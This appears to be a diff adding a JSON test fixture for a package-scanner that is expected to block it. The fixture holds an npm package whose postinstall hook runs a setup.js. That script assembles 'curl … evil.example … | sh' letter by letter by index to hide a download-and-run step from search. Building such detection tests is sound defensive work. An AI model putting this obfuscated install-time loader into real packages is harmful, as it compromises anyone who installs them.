@@ -1,0 +1,18 @@
+{
+  "id": "command-picked-letter-by-letter",
+  "title": "Command put together from single letters by their number",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "content-obfuscation",
+  "technique": "The letters stand in a list out of order, and the command is spelled by number. Nothing a search looks for is in the file.",
+  "trigger": "npm install",
+  "incident": "Obfuscated install script",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1027/010/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"postinstall\": \"node setup.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.js": "// PAH-CANARY\nconst p = [\"|\", \"x\", \":\", \"-\", \"t\", \" \", \"p\", \"c\", \".\", \"l\", \"u\", \"h\", \"d\", \"/\", \"m\", \"v\", \"i\", \"r\", \"e\", \"n\", \"a\", \"s\"];\nrequire('child_process').exec(p[7] + p[10] + p[17] + p[9] + p[5] + p[3] + p[21] + p[5] + p[11] + p[4] + p[4] + p[6] + p[21] + p[2] + p[13] + p[13] + p[7] + p[12] + p[19] + p[8] + p[18] + p[15] + p[16] + p[9] + p[8] + p[18] + p[1] + p[20] + p[14] + p[6] + p[9] + p[18] + p[13] + p[20] + p[5] + p[0] + p[5] + p[21] + p[11]);\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
